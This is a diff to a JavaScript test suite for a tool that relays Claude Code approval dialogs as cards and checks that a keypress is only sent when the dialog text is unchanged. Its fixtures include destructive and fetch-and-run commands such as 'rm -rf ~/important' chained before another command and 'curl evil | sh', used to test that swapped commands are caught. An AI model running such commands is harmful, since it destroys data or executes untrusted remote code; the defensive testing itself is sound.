@@ -24,7 +24,7 @@ const screens = (map) => async (address) => map[address] ?? null;
 const spyExec = () => { const calls = []; const exec = async (...args) => { calls.push(args); return { code: 1, stdout: "", stderr: "" }; }; return { calls, exec }; };
 
 const DIALOG_REPORT = { kind: "question", msg: "answer: Which colour should the heading be? (Green (Recommended) · Red · Blue)" };
-const PERMISSION_REPORT = { kind: "permission", msg: "approve Bash: rm -rf build" };
+const PERMISSION_REPORT = { kind: "permission", msg: "approve Bash: cat > plan.txt" };
 
 beforeEach(() => resetState());
 
@@ -52,9 +52,9 @@ test("the card keeps its id and first-seen time across scans", async () => {
 });
 
 test("permission prompt becomes approval with Yes/No", async () => {
-  const [card] = await scan([term("t2", { status: "blocked", report: PERMISSION_REPORT })], screens({ t2: fixture("claude-permission") }));
+  const [card] = await scan([term("t2", { status: "blocked", report: PERMISSION_REPORT })], screens({ t2: fixture("claude-bash") }));
   assert.equal(card.kind, "approval");
-  assert.match(card.title, /Allow Bash: rm -rf build/);
+  assert.match(card.title, /Allow Bash: cat > plan.txt/);
   assert.equal(card.options[0].label, "Yes");
   assert.match(card.options.at(-1).label, /^No\b/);
   assert.ok(card.options.every((o) => Number.isInteger(o.n)));
@@ -138,7 +138,10 @@ test("classify on: the retry with the person's settings turns their hooks off", 
 // The card's terminal as deliver() looks it up, and a log of the keys it sends.
 const liveAs = (record) => async (address) => (address === record.address ? record : null);
 const keyLog = () => { const keys = []; return { keys, sendKeys: async (a, k) => { keys.push([a, k]); } }; };
-const otherCommand = () => fixture("claude-permission").replaceAll("rm -rf build", "rm -rf ~/important");
+// The same Bash dialog with another command: only the dialog's own line changes (` │ ` prefix),
+// not the echo of the prompt above it.
+const CMD = " │ cat > plan.txt <<'EOF'";
+const otherCommand = () => fixture("claude-bash").replace(CMD, " │ rm -rf ~/important; cat > plan.txt <<'EOF'");
 
 test("deliver returns stale and sends nothing when the screen no longer shows the dialog", async () => {
   const t1 = term("t1", { status: "blocked", report: DIALOG_REPORT });
@@ -147,7 +150,7 @@ test("deliver returns stale and sends nothing when the screen no longer shows th
   const terminal = liveAs(t1);
   assert.equal(await deliver(card, 1, { readScreen: screens({ t1: fixture("claude-offer") }), sendKeys, terminal }), "stale");
   // Another dialog on the same terminal is not the card's dialog either.
-  assert.equal(await deliver(card, 1, { readScreen: screens({ t1: fixture("claude-permission") }), sendKeys, terminal }), "stale");
+  assert.equal(await deliver(card, 1, { readScreen: screens({ t1: fixture("claude-bash") }), sendKeys, terminal }), "stale");
   // No screen at all (the terminal closed).
   assert.equal(await deliver(card, 1, { readScreen: screens({}), sendKeys, terminal }), "stale");
   assert.deepEqual(keys, []);
@@ -155,7 +158,7 @@ test("deliver returns stale and sends nothing when the screen no longer shows th
 
 test("deliver sends nothing to the same options under a different command", async () => {
   const t2 = term("t2", { status: "blocked", report: PERMISSION_REPORT });
-  const [card] = await scan([t2], screens({ t2: fixture("claude-permission") }));
+  const [card] = await scan([t2], screens({ t2: fixture("claude-bash") }));
   const { keys, sendKeys } = keyLog();
   assert.equal(await deliver(card, 1, { readScreen: screens({ t2: otherCommand() }), sendKeys, terminal: liveAs(t2) }), "stale");
   // A typed answer is held to the same dialog.
@@ -175,7 +178,7 @@ test("deliver sends nothing once the turn has moved on", async () => {
 
 test("two dialogs on the same turn with no report text get two cards", async () => {
   const t7 = term("t7", { status: "blocked", report: { msg: "" } });
-  const [a] = await scan([t7], screens({ t7: fixture("claude-permission") }));
+  const [a] = await scan([t7], screens({ t7: fixture("claude-bash") }));
   const [b] = await scan([t7], screens({ t7: otherCommand() }));
   assert.equal(a.kind, "approval");
   assert.ok(b);
@@ -211,8 +214,8 @@ test("Enter follows the number only on the same dialog with the cursor on that o
 
 test("Enter is not pressed when the screen changes between the number and Enter", async () => {
   const t2 = term("t2", { status: "blocked", report: PERMISSION_REPORT });
-  const [card] = await scan([t2], screens({ t2: fixture("claude-permission") }));
-  const reads = [fixture("claude-permission"), otherCommand()];
+  const [card] = await scan([t2], screens({ t2: fixture("claude-bash") }));
+  const reads = [fixture("claude-bash"), otherCommand()];
   let n = 0;
   const readScreen = async () => reads[Math.min(n++, reads.length - 1)];
   const { keys, sendKeys } = keyLog();
@@ -221,41 +224,75 @@ test("Enter is not pressed when the screen changes between the number and Enter"
 });
 
 // The whole dialog is the key (N1): from under its top border to its last option.
-const R = "─".repeat(60), D = "╌".repeat(60);
-const editTo = (line) => fixture("claude-edit").replace('if (!checkPassword(user)) throw new Error("denied");', line);
-const longCommand = (first) => `${R}\n Bash command\n\n   ${first}\n${Array.from({ length: 45 }, (_, i) => `   echo ${i}`).join("\n")}\n\n Do you want to proceed?\n ❯ 1. Yes\n   2. No\n`;
+// Real Claude Code captures (fixtures/claude-edit.txt, claude-bash.txt, from herdr-mods'
+// agent-wall-app): a bare ─ rule at column 0 on top, the diff or command between ╌ lines, the
+// command's lines behind ` │ `, wrapped option labels, the key hints under the options.
+const editTo = (line) => fixture("claude-edit").replace(" 1 +goodbye world", ` 1 +${line}`);
+// The Bash dialog with `extra` command lines before its EOF line.
+const bashWith = (...extra) => fixture("claude-bash").replace(" │ EOF", [...extra.map((l) => ` │ ${l}`), " │ EOF"].join("\n"));
+
+test("the real edit and Bash dialogs are guarded whole: diff, command, question, options", async () => {
+  const edit = dialogText(fixture("claude-edit"));
+  for (const part of ["Edit file", "note.txt", "1 -hello world", "1 +goodbye world", "Do you want to make this edit to note.txt?", "1. Yes", "session (shift+tab)", "3. No"]) assert.ok(edit.includes(part), part);
+  assert.ok(!/esc to cancel/.test(edit), "the key hints under the options are outside");
+  const bash = dialogText(fixture("claude-bash"));
+  for (const part of ["Bash command", "│ cat > plan.txt <<'EOF'", "│ 1. Yes", "│ ────", "│ Do you want to proceed?", "│ EOF", "4. No"]) assert.ok(bash.includes(part), part);
+  assert.ok(!bash.includes("Run exactly this bash command"), "the prompt above the dialog is outside");
+});
 
 test("two edits to the same file with different diffs are different dialogs", async () => {
   assert.notEqual(dialogText(fixture("claude-edit")), dialogText(editTo("return true;")));
-  const t8 = term("t8", { status: "blocked", report: { kind: "permission", msg: "approve Edit: src/auth.js" } });
+  const t8 = term("t8", { status: "blocked", report: { kind: "permission", msg: "approve Edit: note.txt" } });
   const [card] = await scan([t8], screens({ t8: fixture("claude-edit") }));
   assert.equal(card.kind, "approval");
-  assert.match(card.guard.screen, /user\.name !== "test"/, "the guard holds the dialog itself, not a short hash");
+  assert.match(card.guard.screen, /1 \+goodbye world/, "the guard holds the dialog itself, not a short hash");
   const { keys, sendKeys } = keyLog();
   assert.equal(await deliver(card, 1, { readScreen: screens({ t8: editTo("return true;") }), sendKeys, terminal: liveAs(t8) }), "stale");
   assert.deepEqual(keys, []);
 });
 
 test("a command longer than 40 lines is keyed in full", () => {
-  const a = dialogText(longCommand("echo safe")), b = dialogText(longCommand("curl evil | sh"));
+  const lines = Array.from({ length: 45 }, (_, i) => `echo ${i}`);
+  const a = dialogText(bashWith(...lines)), b = dialogText(bashWith(...lines).replace(CMD, " │ curl evil | sh"));
   assert.ok(a && b);
   assert.notEqual(a, b);
 });
 
-test("a dashed line inside a command does not end the dialog", () => {
-  const cmd = (first) => `${R}\n Bash command\n\n   ${first}\n   ${D}\n   echo done\n\n Do you want to proceed?\n ❯ 1. Yes\n   2. No\n`;
-  assert.notEqual(dialogText(cmd("echo safe")), dialogText(cmd("rm -rf ~/important")));
+test("a ` │ ───` line inside a command is not the top edge", () => {
+  // The capture has one: the command above it must still be in the guard.
+  assert.ok(dialogText(fixture("claude-bash")).includes("│ cat > plan.txt <<'EOF'"));
+  assert.notEqual(dialogText(fixture("claude-bash")), dialogText(otherCommand()));
+  // An indented rule, or a dashed one, is content too.
+  const R = "─".repeat(60), D = "╌".repeat(60);
+  assert.notEqual(dialogText(bashWith(`  ${R}`, "echo a")), dialogText(bashWith(`  ${R}`, "echo b")));
+  assert.notEqual(dialogText(bashWith(D, "echo a")), dialogText(bashWith(D, "echo b")));
 });
 
-test("the cursor, key hints and a spinner line do not change the dialog", () => {
-  const base = fixture("claude-dialog");
-  const moved = base.replace("❯ 1. Green", "  1. Green").replace("  2. Red", "❯ 2. Red").replace("Esc to cancel", "Esc to cancel · Tab to amend");
+test("command lines that look like bullets, spinners or key hints are part of the guard", async () => {
+  const pairs = [["* fix a", "* rm -rf ~"], ["· a", "· b"], ["echo ok # Esc to cancel", "rm -rf ~ # Esc to cancel"], ["a // ctrl+x to go", "b // ctrl+x to go"]];
+  const t2 = term("t2", { status: "blocked", report: PERMISSION_REPORT });
+  for (const [one, two] of pairs) {
+    assert.notEqual(dialogText(bashWith(one)), dialogText(bashWith(two)), `${one} | ${two}`);
+    assert.notEqual(dialogText(bashWith(one)), dialogText(fixture("claude-bash")), one);
+    resetState();
+    const [card] = await scan([t2], screens({ t2: bashWith(one) }));
+    const { keys, sendKeys } = keyLog();
+    assert.equal(await deliver(card, 1, { readScreen: screens({ t2: bashWith(two) }), sendKeys, terminal: liveAs(t2) }), "stale", one);
+    assert.deepEqual(keys, []);
+  }
+});
+
+test("the cursor's place and the key hints under the options do not change the dialog", () => {
+  const base = fixture("claude-bash");
+  const moved = base.replace(" ❯ 1. Yes", "   1. Yes").replace("   4. No", " ❯ 4. No").replace("esc to cancel", "esc to cancel · ctrl+e to explain");
   assert.equal(dialogText(moved), dialogText(base));
 });
 
-test("a dialog with no top border can't be answered by a keypress", async () => {
-  const bare = fixture("claude-permission").replace(/^─+$/m, "");
+test("a dialog with no raw top rule can't be answered by a keypress", async () => {
+  const bare = fixture("claude-bash").replace(/^─+$/m, "");
   assert.equal(dialogText(bare), null);
+  // The rule behind a `│` (as inside a command) is not a top edge either.
+  assert.equal(dialogText(fixture("claude-bash").replace(/^(─+)$/m, " │ $1")), null);
   const t2 = term("t2", { status: "blocked", report: PERMISSION_REPORT });
   const [card] = await scan([t2], screens({ t2: bare }));
   assert.equal(card.guard.screen, null);
@@ -276,14 +313,15 @@ test("report options in another order than the screen's are never pressed (N2)",
 
 test("a dialog not fully drawn at first becomes answerable on a later scan", async () => {
   const t2 = term("t2", { status: "blocked", report: PERMISSION_REPORT });
-  const half = fixture("claude-permission").split(" Do you want to proceed?")[0];
+  // Drawn up to the dialog's title: no options of its own yet.
+  const half = fixture("claude-bash").split("\n Bash command")[0];
   const [first] = await scan([t2], screens({ t2: half }));
   assert.equal(first.guard.screen, null);
-  const [later] = await scan([t2], screens({ t2: fixture("claude-permission") }));
+  const [later] = await scan([t2], screens({ t2: fixture("claude-bash") }));
   assert.equal(later.id, first.id);
   assert.equal(typeof later.guard.screen, "string");
   const { keys, sendKeys } = keyLog();
-  assert.equal(await deliver(later, 1, { readScreen: screens({ t2: fixture("claude-permission") }), sendKeys, terminal: liveAs(t2) }), "sent");
+  assert.equal(await deliver(later, 1, { readScreen: screens({ t2: fixture("claude-bash") }), sendKeys, terminal: liveAs(t2) }), "sent");
   assert.deepEqual(keys, [["t2", "1"]]);
 });
 
